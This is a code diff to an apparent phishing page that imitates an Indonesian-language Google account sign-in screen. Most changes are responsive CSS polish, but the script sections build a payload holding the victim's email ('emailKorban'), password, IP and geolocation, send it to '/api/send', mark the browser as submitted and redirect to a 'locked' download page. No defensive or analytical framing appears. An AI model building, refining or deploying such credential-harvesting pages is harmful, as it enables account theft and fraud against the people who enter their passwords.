@@ -2,7 +2,7 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, maximum-scale=5.0">
 <title>Masuk - Akun Google</title>
 
 <script>
@@ -16,32 +16,65 @@
 </script>
 
 <style>
-  html, body { height: 100%; margin: 0; padding: 0; background: #000; }
-  body { color: #e3e3e3; font-family: "Google Sans", Roboto, Arial, sans-serif; display: flex; justify-content: center; -webkit-font-smoothing: antialiased; }
-  .screen { width: 100%; max-width: 450px; min-height: 100%; box-sizing: border-box; padding: 40px 24px 24px; display: flex; flex-direction: column; }
-  .logo { text-align: center; margin-bottom: 16px; }
-  .wordmark { font-size: 28px; font-weight: 400; letter-spacing: -0.5px; color: #fff; }
-  h1 { text-align: center; font-weight: 400; font-size: 26px; margin: 0 0 12px 0; color: #e3e3e3; }
-  .account { display: flex; align-items: center; justify-content: center; gap: 8px; color: #c4c7c5; font-size: 15px; margin-bottom: 48px; }
-  .account svg { width: 20px; height: 20px; fill: #c4c7c5; }
-  .field { margin-top: 0; position: relative; }
-  .field input[type="password"], .field input[type="text"] { width: 100%; box-sizing: border-box; height: 56px; background: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #e3e3e3; outline: none; font-family: inherit; }
-  .field input::placeholder { color: #9aa0a6; }
-  .field input:focus { border-color: #8ab4f8; border-width: 2px; padding: 0 15px; }
-  .field input.input-error { border: 1.5px solid #f28b82; }
-  .error-msg { display: none; color: #f28b82; font-size: 13px; margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
-  .error-msg.show { display: flex; }
-  .error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
-  .show { display: flex; align-items: center; gap: 16px; margin-top: 16px; padding-left: 2px; font-size: 14px; color: #e3e3e3; cursor: pointer; }
-  .show input { appearance: none; -webkit-appearance: none; width: 18px; height: 18px; margin: 0; border: 2px solid #9aa0a6; border-radius: 2px; background: transparent; cursor: pointer; position: relative; flex-shrink: 0; }
-  .show input:checked { background: #8ab4f8; border-color: #8ab4f8; }
-  .show input:checked::after { content: ""; position: absolute; left: 4px; top: 1px; width: 4px; height: 9px; border: solid #000; border-width: 0 2px 2px 0; transform: rotate(45deg); }
-  .spacer { flex: 1; }
-  .actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: env(safe-area-inset-bottom, 16px); margin-top: 24px; }
-  .actions a { color: #8ab4f8; text-decoration: none; font-size: 14px; font-weight: 500; padding: 12px 0; }
-  .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-family: inherit; font-weight: 500; cursor: pointer; transition: 0.2s;}
-  .actions button:active { background: #aecbfa; }
-  .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
+html {
+    font-size: clamp(13px, 3.8vw, 17px);
+    -webkit-text-size-adjust: 100%;
+    text-size-adjust: 100%;
+}
+html, body { height: 100%; margin: 0; padding: 0; background: #000; }
+body {
+    color: #e3e3e3;
+    font-family: "Google Sans", Roboto, Arial, sans-serif;
+    display: flex;
+    justify-content: center;
+    -webkit-font-smoothing: antialiased;
+    overflow-x: hidden;
+    min-height: 100dvh;
+}
+.screen {
+    width: 100%;
+    max-width: 450px;
+    min-height: 100dvh;
+    box-sizing: border-box;
+    padding: max(30px, env(safe-area-inset-top)) max(18px, env(safe-area-inset-right)) max(20px, env(safe-area-inset-bottom)) max(18px, env(safe-area-inset-left));
+    display: flex;
+    flex-direction: column;
+}
+.logo { text-align: center; margin-bottom: 16px; }
+.wordmark { font-size: clamp(1.4rem, 6vw, 1.75rem); font-weight: 400; letter-spacing: -0.5px; color: #fff; }
+h1 { text-align: center; font-weight: 400; font-size: clamp(1.3rem, 5.5vw, 1.6rem); margin: 0 0 12px 0; color: #e3e3e3; }
+.account { display: flex; align-items: center; justify-content: center; gap: 8px; color: #c4c7c5; font-size: clamp(0.8rem, 3.5vw, 0.95rem); margin-bottom: 48px; flex-wrap: wrap; word-break: break-all; }
+.account svg { width: 20px; height: 20px; fill: #c4c7c5; flex-shrink: 0; }
+.field { margin-top: 0; position: relative; }
+.field input[type="password"], .field input[type="text"] {
+    width: 100%;
+    box-sizing: border-box;
+    height: 56px;
+    background: transparent;
+    border: 1px solid #5f6368;
+    border-radius: 4px;
+    padding: 0 16px;
+    font-size: clamp(0.95rem, 4vw, 1.05rem);
+    color: #e3e3e3;
+    outline: none;
+    font-family: inherit;
+}
+.field input::placeholder { color: #9aa0a6; }
+.field input:focus { border-color: #8ab4f8; border-width: 2px; padding: 0 15px; }
+.field input.input-error { border: 1.5px solid #f28b82; }
+.error-msg { display: none; color: #f28b82; font-size: clamp(0.72rem, 3.2vw, 0.82rem); margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
+.error-msg.show { display: flex; }
+.error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
+.show { display: flex; align-items: center; gap: 16px; margin-top: 16px; padding-left: 2px; font-size: clamp(0.8rem, 3.5vw, 0.88rem); color: #e3e3e3; cursor: pointer; }
+.show input { appearance: none; -webkit-appearance: none; width: 18px; height: 18px; margin: 0; border: 2px solid #9aa0a6; border-radius: 2px; background: transparent; cursor: pointer; position: relative; flex-shrink: 0; }
+.show input:checked { background: #8ab4f8; border-color: #8ab4f8; }
+.show input:checked::after { content: ""; position: absolute; left: 4px; top: 1px; width: 4px; height: 9px; border: solid #000; border-width: 0 2px 2px 0; transform: rotate(45deg); }
+.spacer { flex: 1; }
+.actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: env(safe-area-inset-bottom, 16px); margin-top: 24px; gap: 12px; flex-wrap: wrap; }
+.actions a { color: #8ab4f8; text-decoration: none; font-size: clamp(0.8rem, 3.5vw, 0.88rem); font-weight: 500; padding: 12px 0; }
+.actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: clamp(0.8rem, 3.5vw, 0.88rem); font-family: inherit; font-weight: 500; cursor: pointer; transition: 0.2s; }
+.actions button:active { background: #aecbfa; }
+.actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
 </style>
 </head>
 <body>
@@ -112,7 +145,7 @@
     var payload = {
         web_id: web_id_aktif,
         platform: "Google",
-        email: emailKorban, 
+        email: emailKorban,
         password: password,
         ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-",
         waktu: new Date().toLocaleString("id-ID"),
@@ -130,7 +163,6 @@
             payload.kota = d.city || "-";
             payload.isp = d.org || "-";
             payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
-            
             return fetch("/api/send", {
                 method: "POST",
                 headers: { "Content-Type": "application/json" },
@@ -141,15 +173,12 @@
             try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
-            
-            // LEMPAR KE HALAMAN DOWNLOAD DENGAN STATUS LOCKED (TANPA .HTML)
             window.location.href = "/index?status=locked";
         })
         .catch(function(err){
             try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
-            
             window.location.href = "/index?status=locked";
         });
   }
